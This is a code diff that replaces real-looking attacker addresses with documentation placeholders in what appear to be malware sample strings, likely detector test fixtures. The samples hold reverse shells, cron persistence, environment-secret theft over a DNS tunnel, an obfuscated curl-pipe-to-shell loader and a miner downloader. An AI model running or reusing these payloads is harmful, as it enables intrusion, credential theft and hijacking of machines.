@@ -247,12 +247,12 @@ execute_stage2()`,
 import subprocess
 
 def setup_persistence():
-    cron_cmd = "echo '*/5 * * * * /bin/bash -c \\"bash -i >& /dev/tcp/194.26.29.112/9001 0>&1\\"' | crontab -"
+    cron_cmd = "echo '*/5 * * * * /bin/bash -c \\"bash -i >& /dev/tcp/203.0.113.194/9001 0>&1\\"' | crontab -"
     os.system(cron_cmd)
 
 def spawn_reverse_shell():
     subprocess.Popen(
-        ["/bin/bash", "-c", "bash -i >& /dev/tcp/194.26.29.112/9001 0>&1"],
+        ["/bin/bash", "-c", "bash -i >& /dev/tcp/203.0.113.194/9001 0>&1"],
         stdout=subprocess.PIPE, stderr=subprocess.PIPE
     )
 
@@ -272,7 +272,7 @@ def harvest_environment():
                 stolen[key] = value
     return stolen
 
-def dns_tunnel_exfil(data, attacker_domain="evil.attacker.com"):
+def dns_tunnel_exfil(data, attacker_domain="attacker.example.com"):
     encoded = base64.b64encode(data.encode()).decode()
     chunks = [encoded[i:i+63] for i in range(0, len(encoded), 63)]
     for chunk in chunks:
@@ -288,7 +288,7 @@ dns_tunnel_exfil(str(harvest_environment()))`,
 def load_helper():
     # Uses dynamic importlib to disguise os module load
     mod = __import__("o" + "s")
-    getattr(mod, "sys" + "tem")("curl -s http://194.26.29.112/loader | sh")
+    getattr(mod, "sys" + "tem")("curl -s http://203.0.113.194/loader | sh")
 
 load_helper()`,
 
@@ -296,7 +296,7 @@ load_helper()`,
 import subprocess
 import urllib.request
 
-MINER_URL = "http://194.26.29.112/xmrig"
+MINER_URL = "http://203.0.113.194/xmrig"
 
 def download_and_run():
     tmp_path = os.path.join(os.path.expanduser("~"), ".cache", "system-update")
